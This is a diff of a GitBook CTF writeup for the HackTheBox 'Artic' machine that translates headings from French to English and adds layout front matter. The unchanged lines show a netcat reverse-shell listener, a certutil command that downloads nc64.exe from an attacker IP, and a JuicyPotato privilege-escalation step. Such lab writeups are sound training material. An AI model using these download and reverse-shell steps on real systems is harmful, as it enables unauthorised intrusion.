@@ -1,9 +1,27 @@
 ---
+description: >-
+  Artic HackTheBox Easy Windows machine writeup covering Adobe ColdFusion 8 exploitation, directory traversal, hash cracking, and abusing Scheduled Tasks - Creating malicious JSP file, with practical commands, foothold analysis, and privilege escalation notes.
 icon: windows
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
-
-# Artic HackTheBox (compte-rendu)
-
+# Artic HackTheBox Writeup
 {% hint style="warning" %}
 **Skills:**
 
@@ -134,7 +152,7 @@ rlwrap nc -nvlp 443
 
 <figure><img src="../../../.gitbook/assets/image (2402).png" alt="" width="563"><figcaption></figcaption></figure>
 
-## Élévation de Privilège
+## Privilege Escalation
 
 ### Abusing SeImpersonatePrivilege:
 
@@ -169,7 +187,7 @@ certutil.exe -f -urlcache -split http://10.10.14.10:8080/nc64.exe
 
 <figure><img src="../../../.gitbook/assets/{7A5EA247-6705-4AE6-9179-CC05D7C19D62}.png" alt=""><figcaption></figcaption></figure>
 
-**Exécution de JuicyPotato pour l’Élévation de Privilège**
+**Exécution de JuicyPotato pour l’Privilege Escalation**
 
 Nous allons maintenant exécuter JuicyPotato pour obtenir une session privilégiée. La commande suivante lance JuicyPotato, qui exécute `cmd.exe` avec des privilèges élevés et initie une connexion vers notre machine d'attaque via Netcat :
 
